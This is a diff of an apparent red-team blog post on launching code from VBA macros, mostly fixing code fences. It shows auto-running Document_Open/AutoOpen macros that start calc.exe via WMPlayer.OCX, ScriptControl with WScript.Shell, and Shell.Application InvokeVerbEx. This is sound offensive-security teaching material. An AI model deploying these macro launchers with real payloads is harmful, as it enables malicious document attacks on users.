@@ -3,7 +3,7 @@ layout: post
 title: "VBA Bazooka: Different Ways of Launching"
 date: 2025-09-26 19:43:00 +0300
 categories: [Malware Development]
-tags: 
+tags: [vba, macros, initial-access, com, red-team]
 pin: false
 description: Dissecting Advanced VBA Macro Execution Techniques.
 toc: true
@@ -24,7 +24,8 @@ payloads. While traditional methods like `AutoOpen` and `Document_Open` remain p
 
 ## Classic COM Object Launching
 
-vb```Sub Document_Open()
+```vb
+Sub Document_Open()
  MyMacro
 End Sub
 Sub AutoOpen()
@@ -44,7 +45,8 @@ Sub MyMacro()
  Dim wmp As Object
  Set wmp = CreateObject("WMPlayer.OCX")
  wmp.URL = "file:///c:/windows/system32/calc.exe"
-End Sub```
+End Sub
+```
 
 This approach demonstrates multiple COM object abuse techniques:
 
@@ -65,7 +67,8 @@ This approach demonstrates multiple COM object abuse techniques:
 
 ## DotNetToJScript Style Execution
 
-vb```Sub Document_Open()
+```vb
+Sub Document_Open()
  MyMacro
 End Sub
 Sub AutoOpen()
@@ -77,7 +80,8 @@ Sub MyMacro()
  Set sc = CreateObject("ScriptControl")
  sc.Language = "JScript"
  sc.Eval "new ActiveXObject('WScript.Shell').Run('calc.exe',1,false);"
-End Sub```
+End Sub
+```
 
 This technique is particularly interesting because it:
 
@@ -110,7 +114,8 @@ security controls.
 
 ## InvokeVerbEx: File Association Abuse
 
-vb```Sub Document_Open()
+```vb
+Sub Document_Open()
  MyMacro
 End Sub
 Sub AutoOpen()
@@ -119,9 +124,8 @@ End Sub
 Sub MyMacro()
  Dim objShell As Object
  Dim objFolder As Object
- Dim objFolderItem As Object```
+ Dim objFolderItem As Object
 
-```vb
 Set objShell = CreateObject("Shell.Application")
 Set objFolder = objShell.NameSpace("C:\Windows\System32\")
 Set objFolderItem = objFolder.ParseName("calc.exe")
@@ -129,9 +133,9 @@ Set objFolderItem = objFolder.ParseName("calc.exe")
 If Not objFolderItem Is Nothing Then
     objFolderItem.InvokeVerbEx "open"
 End If
-```
 
-End Sub```
+End Sub
+```
 
 This technique demonstrates file association hijacking through Shell.Application:
 
